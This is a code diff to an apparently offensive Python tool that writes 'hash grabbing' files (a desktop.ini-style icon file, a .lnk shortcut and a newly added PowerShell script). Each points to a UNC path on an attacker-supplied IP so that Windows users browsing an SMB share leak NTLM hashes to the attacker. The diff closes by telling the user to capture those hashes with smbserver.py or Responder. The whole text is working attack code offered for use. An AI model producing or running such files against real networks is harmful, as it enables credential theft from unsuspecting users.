@@ -47,6 +47,11 @@ IconResource=\\\\{}\\x\\{}
 IconIndex={}
 '''
 
+ps1 = '''
+# Hash/coercion trigger
+Get-ChildItem "\\\\{}\\icons\\"
+'''
+
 
 def generate(ip, out):
     print("[*] Generating hash grabbing files..")
@@ -79,6 +84,13 @@ def generate(ip, out):
         f.write(ini_payload)
         print(f"[*] Written {fname}")
 
+    # ps1
+    ps1_payload = ps1.format(ip)
+    fname = f'{out}.ps1'
+    with open(fname, 'w+') as f:
+        f.write(ps1_payload)
+        print(f"[*] Written {fname}")
+
     # lnk
     skeleton_path = f"{os.path.dirname(os.path.abspath(__file__))}/skel"
     fname =f"lnk_{random.randint(0, 1000)}.ico"
@@ -88,7 +100,7 @@ def generate(ip, out):
     lnk = Lnk(skeleton_path)
     lnk.icon = f'\\\\{ip}\\x\\{fname}'
     lnk.save(f'{out}.lnk')
-    print(f"[*] Written {fname}")
+    print(f"[*] Written {out}.lnk")
     print("[+] Done, upload files to smb share and capture hashes with smbserver.py/responder")
 
 
